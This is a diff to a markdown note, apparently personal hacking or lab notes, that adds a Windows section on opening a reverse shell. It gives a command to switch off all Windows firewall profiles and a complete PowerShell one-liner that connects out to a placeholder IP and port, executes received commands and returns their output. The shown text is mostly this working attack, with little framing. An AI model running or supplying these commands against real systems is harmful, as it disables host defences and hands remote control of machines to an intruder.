@@ -48,8 +48,13 @@ The "great" thing about this is that if you are able to get that command on a we
 It is also possible that you need to run netcat before accessing the file. 
 
 ## windows 
-You can also do a similar thing on windows, if you can get the firewall down with this command: 
-command prompt command:
+You can also do a similar thing on windows, if you can get the firewall down. To turn off the firewalls I ran command:
+
+- `netsh advfirewall set allprofiles state off`
+
+This turns off all three firewalls that windows has. The two in advanced firewall settings and a hidden one that may have caused problems. 
+
+Once the firewalls were down we could run this command in command prompt to open a reverse shell:
 ```cmd
  powershell -c "$client = New-Object System.Net.Sockets.TCPClient('<target IP>',<port>); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
